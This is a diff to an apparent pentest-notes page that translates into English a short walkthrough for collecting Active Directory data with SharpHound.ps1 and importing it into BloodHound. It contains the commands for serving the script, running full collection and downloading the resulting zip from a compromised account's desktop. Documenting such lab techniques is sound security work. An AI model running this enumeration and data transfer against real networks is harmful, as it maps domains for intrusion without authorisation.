@@ -1,14 +1,38 @@
-﻿---
+---
+description: >-
+  SharpHound PowerShell collection workflow for gathering Active Directory data and importing it into BloodHound.
 icon: diagram-project
+tags:
+  - sharphound
+  - bloodhound
+  - active-directory-enumeration
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: false
+  actions:
+    visible: true
 ---
 
 # SharpHound.ps1
 
-### Collecte d'informations avec SharpHound.ps1 : <a href="#collecte-dinformations-avec-sharphound.ps1" id="collecte-dinformations-avec-sharphound.ps1"></a>
+### Collecting information with SharpHound.ps1: <a href="#collecting-information-with-sharphound.ps1" id="collecting-information-with-sharphound.ps1"></a>
 
 {% embed url="https://github.com/puckiestyle/powershell/blob/master/SharpHound.ps1" %}
 
-### Transfert des données collectées vers un serveur Linux.
+### Transfer of collected data to a Linux server.
 
 ```bash
 python3 -m http.server 80
@@ -26,7 +50,7 @@ Invoke-BloodHound -CollectionMethod All
 
 <figure><img src="../../../.gitbook/assets/image (2122).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous transférons le fichier zip à notre équipe.
+#### We transfer the zip file to our team.
 
 ```bash
 download C:/Users/svc-alfresco/Desktop/bh/20240329121547_BloodHound.zip data.zip
@@ -34,6 +58,6 @@ download C:/Users/svc-alfresco/Desktop/bh/20240329121547_BloodHound.zip data.zip
 
 <figure><img src="../../../.gitbook/assets/image (2123).png" alt=""><figcaption></figcaption></figure>
 
-**Importation du fichier zip dans Bloodhound.**
+**Importing the zip file into BloodHound.**
 
 <figure><img src="../../../.gitbook/assets/image (1555).png" alt=""><figcaption></figcaption></figure>
